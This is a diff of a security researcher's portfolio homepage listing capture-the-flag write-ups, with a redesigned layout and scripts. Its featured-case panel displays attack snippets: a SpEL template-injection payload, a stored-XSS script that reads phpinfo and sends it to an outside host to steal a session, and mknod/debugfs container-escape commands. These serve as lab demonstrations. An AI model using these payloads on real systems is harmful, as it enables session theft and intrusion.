-          <p>A <code>robots.txt</code> leaks a hidden path where a registration form advertises <code>md5(username+ddmm)</code> — a brute-force rabbit hole. The real hint, "an admin monitors new users," is stored XSS: a same-origin XHR steals the admin's <code>HttpOnly</code> session out of a phpinfo body. SSRF → PHP reverse shell, a <code>chisel</code> pivot to the internal MariaDB, then sudo <code>curl -K</code> and sudo <code>apache2</code> module-loading to root.</p>
-          <a class="card-link" href="writeups/robots.html">Read writeup →</a>
-        </article>
-
-        <article class="card" data-search="umbrella tryhackme docker registry api v2 anonymous image layers manifest config blob env leak credentials mysql root md5 john rockyou eval rce node express reverse shell credential reuse ssh container escape cap_mknod mknod proc pid root debugfs block device medium">
-          <div class="card-badges">
-            <span class="badge badge-cat">Docker</span>
-            <span class="badge badge-cat">Container Escape</span>
-            <span class="badge badge-medium">Medium</span>
-          </div>
-          <h3>Umbrella — TryHackMe</h3>
-          <div class="card-divider"></div>
-          <p>An anonymous Docker Registry hands over the app image; the DB password isn't in the code but in the config blob's <code>ENV</code>. MySQL dump → unsalted MD5 → login → <code>eval()</code> RCE as root in the container. Then <code>CAP_MKNOD</code> + <code>/proc/PID/root</code> + <code>debugfs</code> reads the host's raw disk from outside the cgroup.</p>
-          <a class="card-link" href="writeups/umbrella.html">Read writeup →</a>
-        </article>
-
-        <article class="card" data-search="brr tryhackme ics ot scada modbus scadabr default credentials admin plc holding registers raw socket python struct mbap header protocol easy">
-          <div class="card-badges">
-            <span class="badge badge-cat">ICS / OT</span>
-            <span class="badge badge-easy">Easy</span>
-          </div>
-          <h3>Brr — TryHackMe</h3>
-          <div class="card-divider"></div>
-          <p>ScadaBR default creds (admin:admin) expose a Modbus PLC datasource on plc:5020. Skip the SCADA frontend entirely, hand-build an MBAP header over a raw Python socket, and read the flag straight out of the PLC's holding registers.</p>
-          <a class="card-link" href="writeups/brr.html">Read writeup →</a>
-        </article>
-
-        <article class="card" data-search="backtrack tryhackme web linux hard path traversal tomcat war deploy ansible playbook sudo wildcard fnmatch privesc upload filter bypass double extension png php tiocsti tty pushback sigstop pspy wilbur orville">
-          <div class="card-badges">
-            <span class="badge badge-cat">Web</span>
-            <span class="badge badge-cat">Linux</span>
-            <span class="badge badge-hard">Hard</span>
-          </div>
-          <h3>BackTrack — TryHackMe</h3>
-          <div class="card-divider"></div>
-          <p>Path traversal on a Node static server leaks Tomcat creds → WAR deploy foothold. sudo ansible-playbook wildcard bypassed via fnmatch <code>../</code> for <code>tomcat→wilbur</code>. Double-extension + path-traversal upload bypass for <code>wilbur→orville</code>. SIGSTOP + TIOCSTI ioctl TTY pushback for <code>orville→root</code>.</p>
-          <a class="card-link" href="writeups/backtrack.html">Read writeup →</a>
-        </article>
-
-        <article class="card" data-search="support tryhackme web linux medium phpinfo info disclosure password spray brute force lfd local file disclosure skin parameter broken access control idor cookie md5 isituser command injection shell_exec helpdesk admin">
-          <div class="card-badges">
-            <span class="badge badge-cat">Web</span>
-            <span class="badge badge-cat">Access Control</span>
-            <span class="badge badge-medium">Medium</span>
-          </div>
-          <h3>Support — TryHackMe</h3>
-          <div class="card-divider"></div>
-          <p>Password spray for a helpdesk foothold, a theme switcher hiding a local file disclosure, source-leaked secrets, a forged <code>isITUser</code> cookie (md5 of "true") for broken access control, IDOR to the admin account, and a "date" command that pipes straight into shell_exec for RCE.</p>
-          <a class="card-link" href="writeups/support.html">Read writeup →</a>
-        </article>
-
-        <article class="card" data-search="domino tryhackme web linux medium aes js secret jwt forgery rfi rce session cookie forge privesc cron password reuse">
-          <div class="card-badges">
-            <span class="badge badge-cat">Web</span>
-            <span class="badge badge-cat">Linux</span>
-            <span class="badge badge-medium">Medium</span>
-          </div>
-          <h3>Domino — TryHackMe</h3>
-          <div class="card-divider"></div>
-          <p>AES key hardcoded in frontend JS decrypts backup config. Hydra cracks DevOps credentials, session cookie forged for admin. JWT signature verification is commented out. RFI via eval() gives RCE. Password reuse and writable root cron finish the job.</p>
-          <a class="card-link" href="writeups/domino.html">Read writeup →</a>
-        </article>
-
-        <article class="card" data-search="helix hack the box htb ics ot opcua opc ua nifi apache cve-2023-34468 rce h2 aes-gcm decrypt ssh key linux medium reactor privesc">
-          <div class="card-badges">
-            <span class="badge badge-cat">ICS / OT</span>
-            <span class="badge badge-cat">Linux</span>
-            <span class="badge badge-medium">Medium</span>
-          </div>
-          <h3>Helix — Hack The Box</h3>
-          <div class="card-divider"></div>
-          <p>Anonymous NiFi write triggers CVE-2023-34468 H2 RCE. AES-GCM property decryption and a private key from a support bundle yield user. OPC UA reactor manipulation unlocks a NOPASSWD maintenance console for root.</p>
-          <a class="card-link" href="writeups/helix.html">Read writeup →</a>
-        </article>
-
-        <article class="card" data-search="coldstart tryhackme web linux easy ftp ssrf hostname bypass wildcard cron injection privilege escalation">
-          <div class="card-badges">
-            <span class="badge badge-cat">Web</span>
-            <span class="badge badge-cat">Linux</span>
-            <span class="badge badge-easy">Easy</span>
-          </div>
-          <h3>Coldstart — TryHackMe</h3>
-          <div class="card-divider"></div>
-          <p>Anonymous FTP leaks source code. SSRF bypasses hostname allowlist to read internal admin notes. Wildcard injection in cron job escalates to root.</p>
-          <a class="card-link" href="writeups/coldstart.html">Read writeup →</a>
-        </article>
-
-        <article class="card" data-search="silent monitor tryhackme web linux medium sqli auth bypass command injection newline waf bypass keepass kdbx pykeepass">
-          <div class="card-badges">
-            <span class="badge badge-cat">Web</span>
-            <span class="badge badge-cat">Linux</span>
-            <span class="badge badge-medium">Medium</span>
-          </div>
-          <h3>Silent Monitor — TryHackMe</h3>
-          <div class="card-divider"></div>
-          <p>SQLi auth bypass in both login fields. Command injection with newline WAF bypass for RCE. KeePass KDBX v4 database cracked with pykeepass to recover credentials.</p>
-          <a class="card-link" href="writeups/silent-monitor.html">Read writeup →</a>
-        </article>
-
-        <article class="card" data-search="interceptor tryhackme web linux medium bak source disclosure mass assignment otp bypass command injection">
-          <div class="card-badges">
-            <span class="badge badge-cat">Web</span>
-            <span class="badge badge-cat">Linux</span>
-            <span class="badge badge-medium">Medium</span>
-          </div>
-          <h3>Interceptor — TryHackMe</h3>
-          <div class="card-divider"></div>
-          <p>.bak source disclosure leaks admin credentials. OTP bypassed via mass-assignment. Client-side-only filter leaves feed importer open to backtick command injection.</p>
-          <a class="card-link" href="writeups/interceptor.html">Read writeup →</a>
-        </article>
-
-        <article class="card" data-search="recruit portal tryhackme web linux easy ssrf sqli log analysis">
-          <div class="card-badges">
-            <span class="badge badge-cat">Web</span>
-            <span class="badge badge-cat">Linux</span>
-            <span class="badge badge-easy">Medium</span>
-          </div>
-          <h3>Recruit Portal — TryHackMe</h3>
-          <div class="card-divider"></div>
-          <p>Exposed mail log leaks internal email hinting at config.php. SSRF via file:// reads credentials. Authenticated dashboard has raw SQLi — dumped with sqlmap for full admin access.</p>
-          <a class="card-link" href="writeups/recruit.html">Read writeup →</a>
-        </article>
-
-        <article class="card" data-search="logging hack the box htb active directory windows hard shadow credentials esc17 wsus dll hijack">
-          <div class="card-badges">
-            <span class="badge badge-cat">Active Directory</span>
-            <span class="badge badge-cat">Windows</span>
-            <span class="badge badge-hard">Hard</span>
-          </div>
-          <h3>Logging — Hack The Box</h3>
-          <div class="card-divider"></div>
-          <p>Shadow Credentials against an MSA, DLL hijack via scheduled task, ESC17 ADCS abuse and WSUS MitM for SYSTEM on a Windows Server 2019 DC.</p>
-          <a class="card-link" href="writeups/logging.html">Read writeup →</a>
-        </article>
-
-        <article class="card" data-search="devarea hack the box htb web linux medium ssrf lfi cve jar hoverfly bash binary">
-          <div class="card-badges">
-            <span class="badge badge-cat">Web</span>
-            <span class="badge badge-cat">Linux</span>
-            <span class="badge badge-medium">Medium</span>
-          </div>
-          <h3>DevArea — Hack The Box</h3>
-          <div class="card-divider"></div>
-          <p>JAR analysis, CVE-2022-46364 SSRF→LFI for credential extraction, Hoverfly command injection RCE, and writable bash binary replacement for root.</p>
-          <a class="card-link" href="writeups/devarea.html">Read writeup →</a>
-        </article>
-
-        <article class="card" data-search="conversor hack the box htb web medium season 9">
-          <div class="card-badges">
-            <span class="badge badge-cat">Web</span>
-            <span class="badge badge-medium">Medium</span>
-          </div>
-          <h3>Conversor — Hack The Box</h3>
-          <div class="card-divider"></div>
-          <p>Input validation analysis on a conversion utility. Exploitation via crafted payloads to achieve unintended code paths and flag extraction.</p>
-          <a class="card-link" href="writeups/conversor.html">Read writeup →</a>
-        </article>
-
-        <article class="card" data-search="bookstore tryhackme web api rest fuzzing medium">
-          <div class="card-badges">
-            <span class="badge badge-cat">Web</span>
-            <span class="badge badge-medium">Medium</span>
-          </div>
-          <h3>Bookstore — TryHackMe</h3>
-          <div class="card-divider"></div>
-          <p>REST API enumeration through fuzzing, authentication bypass, and local file inclusion chain leading to remote code execution.</p>
-          <a class="card-link" href="writeups/bookstore.html">Read writeup →</a>
-        </article>
-
-
-      </div>
-
-      <p class="no-results" id="noResults" role="status">No results found for that query.</p>
-
-      <!-- EXPLOIT ANALYSIS -->
-      <div class="section-header" style="margin-top: 72px;">
-        <span class="section-label">02</span>
-        <h2 class="section-title">Security Research</h2>
-      </div>
-
-      <div class="cards-grid">
-        <article class="card" data-search="exploit analysis cve-2025-6018 cve-2025-6019 exploit chain vulnerability research">
-          <div class="card-badges">
-            <span class="badge badge-cat">Security Research</span>
-            <span class="badge badge-hard">Advanced</span>
-          </div>
-          <h3>Exploit-Chain-CVE-2025-6018-6019</h3>
-          <div class="card-divider"></div>
-          <p>In-depth analysis of a chained exploit path across two CVEs. Vulnerability interaction, root cause breakdown, and weaponization logic.</p>
-          <a class="card-link" href="writeups/cve-2025-6018-6019.html">Read analysis →</a>
-        </article>
-      </div>
-
-      <!-- TOOLS / PROJECTS -->
-      <div class="section-header" id="tools" style="margin-top: 72px;">
-        <span class="section-label">03</span>
-        <h2 class="section-title">Tools</h2>
-      </div>
-
-      <div class="cards-grid">
-        <article class="card" data-search="pcap-triage pcap triage network forensics ot ics scada modbus mbap industrial python scapy detector port scan syn fin udp null xmas arp spoofing dns tunneling function code sweep dangerous commands force listen only broadcast write allow-master allow-writer schema_version streaming json">
-          <div class="card-badges">
-            <span class="badge badge-cat">Tool</span>
-            <span class="badge badge-cat">ICS / OT</span>
-            <span class="badge badge-cat">Python</span>
-          </div>
-          <h3>PCAP-Triage</h3>
-          <div class="card-divider"></div>
-          <p>Offline analysis of <code>.pcap</code> / <code>.pcapng</code>. Generic traffic statistics, five scan detectors, ARP spoofing and DNS tunneling — then an MBAP parser of its own and four Modbus/TCP detectors: a function-code sweep, dangerous diagnostic and write commands, and unauthorized masters and writers against <code>--allow-master</code> / <code>--allow-writer</code> lists. 301 tests, deterministic JSON output.</p>
-          <a class="card-link" href="projects/pcap-triage.html">Read project page →</a>
-        </article>
-      </div>
-
-    </div>
+    </section>
   </main>
 
   <!-- FOOTER -->
-  <footer>
-    <div class="footer-inner">
-      <span class="footer-copy">© 2026 Maks Huseynli</span>
+  <footer class="footer">
+    <div class="wrap footer-inner">
+      <span class="footer-copy">© 2026 Maks Huseynli · cybermaksx.com</span>
       <div class="footer-links">
         <a href="about.html">About</a>
         <a href="methodology.html">Methodology</a>
+        <a href="talks/breach-and-climb/index.html">Talks</a>
         <a href="contact.html">Contact</a>
       </div>
     </div>
   </footer>
 
   <script>
-    // Mobile nav
-    const toggle = document.getElementById('navToggle');
+    // ── ASCII backdrop ──
+    (function () {
+      const el = document.getElementById('ascii');
+      const glyphs = ['/', '\\', '+', '=', '-', '~', '*', ':', '.', ' ', ' ', ' '];
+      function draw() {
+        const cols = Math.ceil(el.clientWidth / 7.3) + 2;
+        const rows = Math.ceil(el.clientHeight / 18) + 1;
+        let out = '';
+        for (let r = 0; r < rows; r++) {
+          for (let c = 0; c < cols; c++) {
+            // deterministic pseudo-noise in diagonal bands
+            const v = Math.sin(c * 0.21 + r * 0.37) + Math.cos(c * 0.07 - r * 0.19) + Math.sin((c + r) * 0.9) * 0.4;
+            out += glyphs[Math.abs(Math.floor(v * 4)) % glyphs.length];
+          }
+          out += '\n';
+        }
+        el.textContent = out;
+      }
+      draw();
+      let t; addEventListener('resize', () => { clearTimeout(t); t = setTimeout(draw, 150); });
+    })();
+
+    // ── Mobile nav ──
     const navLinks = document.getElementById('navLinks');
-    toggle.addEventListener('click', () => navLinks.classList.toggle('open'));
+    document.getElementById('navToggle').addEventListener('click', () => navLinks.classList.toggle('open'));
+    navLinks.addEventListener('click', e => { if (e.target.closest('a')) navLinks.classList.remove('open'); });
 
-    // Search
+    // ── Featured case panel ──
+    const esc = s => s.replace(/&/g, '&amp;').replace(/</g, '&lt;').replace(/>/g, '&gt;');
+    const cases = [
+      {
+        label: 'Case 01: SSTI → XXE', title: 'RedPanda — Hack The Box', link: 'writeups/redpanda.html',
+        summary: 'A Thymeleaf search box blocks $, _ and ~ — but not *{}. One SpEL expression later, a root cron job reads attacker-controlled logs.',
+        code: [['c', '// blacklist: $ _ ~   →   selection expression slips through'], ['', 'POST /search'], ['k', 'name=*{T(java.lang.Runtime).getRuntime().exec("id")}'], ['c', '// uid=1000(woodenk) — foothold']],
+        facts: [['Foothold', 'SpEL SSTI → RCE'], ['Pivot', 'UA log injection + EXIF path traversal'], ['Root', 'XXE leaks root SSH key']],
+        tags: ['Web', 'Java', 'Easy']
+      },
+      {
+        label: 'Case 02: XSS → SSRF', title: 'Robots — TryHackMe', link: 'writeups/robots.html',
+        summary: 'The md5(username+ddmm) form is a rabbit hole. An admin who reviews new users is the real way in.',
+        code: [['c', '// stored XSS in username, same-origin read of phpinfo'], ['k', '<script>fetch("/server_info.php")'], ['k', '  .then(r=>r.text()).then(t=>fetch("//10.0.0.1/?"+btoa(t)))<\/script>'], ['c', '// HttpOnly PHPSESSID leaks from the phpinfo body']],
+        facts: [['Foothold', 'Stored XSS → session'], ['Pivot', 'SSRF + chisel to MariaDB'], ['Root', 'sudo curl -K, sudo apache2']],
+        tags: ['Web', 'XSS', 'Hard']
+      },
+      {
+        label: 'Case 03: Container escape', title: 'Umbrella — TryHackMe', link: 'writeups/umbrella.html',
+        summary: 'An anonymous Docker Registry ships the app image. The secret is not in the code — it is in the image config.',
+        code: [['', 'GET /v2/umbrella/timetracking/manifests/latest'], ['c', '// config blob → "Env": ["DB_PASS=…"]'], ['k', 'mknod hostdisk b 253 0   # inside container'], ['k', 'debugfs -R "cat /root/root.txt" /proc/$PID/root/hostdisk'], ['c', '// CAP_MKNOD: read the host disk raw']],
+        facts: [['Foothold', 'Registry ENV leak → eval() RCE'], ['Pivot', 'MD5 crack + credential reuse'], ['Root', 'CAP_MKNOD + debugfs']],
+        tags: ['Docker', 'Linux', 'Medium']
+      }
+    ];
+    const tabs = document.querySelectorAll('.case-tab');
+    function showCase(i) {
+      const c = cases[i];
+      tabs.forEach((t, j) => t.setAttribute('aria-selected', String(i === j)));
+      document.getElementById('caseLabel').textContent = c.label;
+      document.getElementById('caseTitle').textContent = c.title;
+      document.getElementById('caseSummary').textContent = c.summary;
+      document.getElementById('caseCode').innerHTML = c.code.map(([k, s]) => k ? `<span class="${k}">${esc(s)}</span>` : esc(s)).join('\n');
+      document.getElementById('caseFacts').innerHTML = c.facts.map(([k, v]) => `<div><small>${k}</small>${esc(v)}</div>`).join('');
+      document.getElementById('caseTags').innerHTML = c.tags.map(t => `<span class="tag${/^(easy|medium|hard)$/i.test(t) ? ' ' + t.toLowerCase() : ''}">${t}</span>`).join('');
+      document.getElementById('caseLink').href = c.link;
+    }
+    tabs.forEach(t => t.addEventListener('click', () => showCase(+t.dataset.case)));
+    showCase(0);
+
+    // ── Write-up filter ──
+    const posts = [...document.querySelectorAll('#grid .post')];
     const search = document.getElementById('searchInput');
-    const cards  = document.querySelectorAll('.card');
-    const noRes  = document.getElementById('noResults');
-    const grid   = document.getElementById('cardsGrid');
-
-    search.addEventListener('input', () => {
+    const chips = document.querySelectorAll('.chip');
+    const count = document.getElementById('count');
+    const empty = document.getElementById('empty');
+    let filter = 'all';
+    function apply() {
       const q = search.value.toLowerCase().trim();
-      let visible = 0;
-      cards.forEach(c => {
-        const text = c.dataset.search + ' ' + c.querySelector('h3').textContent + ' ' + c.querySelector('p').textContent;
-        const show = !q || text.toLowerCase().includes(q);
-        c.classList.toggle('hidden', !show);
-        if (show) visible++;
+      let n = 0;
+      posts.forEach(p => {
+        const okTag = filter === 'all' || p.dataset.tags.split(' ').includes(filter);
+        const okQ = !q || (p.dataset.search + ' ' + p.textContent).toLowerCase().includes(q);
+        p.hidden = !(okTag && okQ);
+        if (!p.hidden) n++;
       });
-      noRes.style.display = visible === 0 && q ? 'block' : 'none';
-      grid.style.display  = visible === 0 && q ? 'none'  : '';
+      count.textContent = `${n} of ${posts.length} write-ups`;
+      empty.style.display = n ? 'none' : 'block';
+    }
+    chips.forEach(c => c.addEventListener('click', () => {
+      filter = c.dataset.filter;
+      chips.forEach(x => x.setAttribute('aria-pressed', String(x === c)));
+      apply();
+    }));
+    search.addEventListener('input', apply);
+    apply();
+
+    // "/" and nav button focus search
+    const focusSearch = () => { document.getElementById('writeups').scrollIntoView({ behavior: 'smooth' }); setTimeout(() => search.focus({ preventScroll: true }), 300); };
+    document.getElementById('navSearch').addEventListener('click', focusSearch);
+    addEventListener('keydown', e => {
+      if (e.key === '/' && !/input|textarea/i.test(document.activeElement.tagName)) { e.preventDefault(); focusSearch(); }
     });
 
-    // Smooth scroll for anchor links
-    document.querySelectorAll('a[href^="#"]').forEach(a => {
-      a.addEventListener('click', e => {
-        e.preventDefault();
-        const el = document.querySelector(a.getAttribute('href'));
-        if (el) el.scrollIntoView({ behavior: 'smooth' });
-      });
-    });
+    // ── Methodology stages ──
+    const stages = [
+      { cmd: 'nmap -sC -sV -p- --min-rate 5000 -oA scans/full $IP', goal: 'Define the attack surface before touching anything. Every exposed service, subdomain and technology documented. Unexamined scope is risk.', tags: ['DNS enumeration', 'Port scanning', 'Fingerprinting', 'OSINT'] },
+      { cmd: 'ffuf -u http://$IP/FUZZ -w raft-medium-directories.txt -mc all -fc 404', goal: 'Go deeper on each service: version data, misconfigurations, hidden functionality, auth flows. No guessing — systematic coverage.', tags: ['Directory fuzzing', 'Parameter discovery', 'API mapping', 'Auth flow analysis'] },
+      { cmd: "curl -s \"http://$IP/search?q=*{7*7}\" | grep -o 49", goal: 'Filter signal from noise. Validate each candidate vulnerability in isolation before building a chain — false paths waste time later.', tags: ['PoC testing', 'Version checks', 'Exploit conditions', 'Controlled payloads'] },
+      { cmd: "python3 exploit.py --target $IP --encode b64 --lhost tun0", goal: 'Understand what the exploit does at the code level, then adapt it: WAF bypass, encoding, timing, chaining with other findings.', tags: ['Payload crafting', 'Exploit modification', 'WAF evasion', 'Encoding chains'] },
+      { cmd: 'sudo -l; find / -perm -4000 2>/dev/null; ./pspy64', goal: 'Enumerate the local environment for escalation paths — SUID, sudo, writable cron, kernel gaps, credential reuse. Document every path before trying it.', tags: ['SUID', 'Sudo analysis', 'Cron inspection', 'Credential hunting'] },
+      { cmd: '# root.txt ✓  →  why did each step work?', goal: 'Document what the compromised position enables, then root-cause every finding to a specific misconfiguration. The write-up starts here.', tags: ['Lateral movement', 'Data exposure', 'Persistence', 'Root cause analysis'] }
+    ];
+    const stageBtns = document.querySelectorAll('.stage');
+    function showStage(i) {
+      const s = stages[i], n = String(i + 1).padStart(2, '0');
+      stageBtns.forEach((b, j) => b.setAttribute('aria-selected', String(i === j)));
+      document.getElementById('stageMeta').textContent = `Stage ${n} of 06`;
+      document.getElementById('stageCmdLabel').textContent = `Command — stage ${n}`;
+      document.getElementById('stageCmd').innerHTML = `<span class="p">$ </span>${esc(s.cmd)}`;
+      document.getElementById('stageGoal').textContent = s.goal;
+      document.getElementById('stageTags').innerHTML = s.tags.map(t => `<span class="tag">${t}</span>`).join('');
+    }
+    stageBtns.forEach(b => b.addEventListener('click', () => showStage(+b.dataset.stage)));
+    showStage(0);
 
+    // ── Reveal on scroll ──
+    const io = new IntersectionObserver(es => es.forEach(e => { if (e.isIntersecting) { e.target.classList.add('in'); io.unobserve(e.target); } }), { rootMargin: '0px 0px -40px 0px' });
+    document.querySelectorAll('.reveal').forEach(el => io.observe(el));
   </script>
 </body>
 </html>
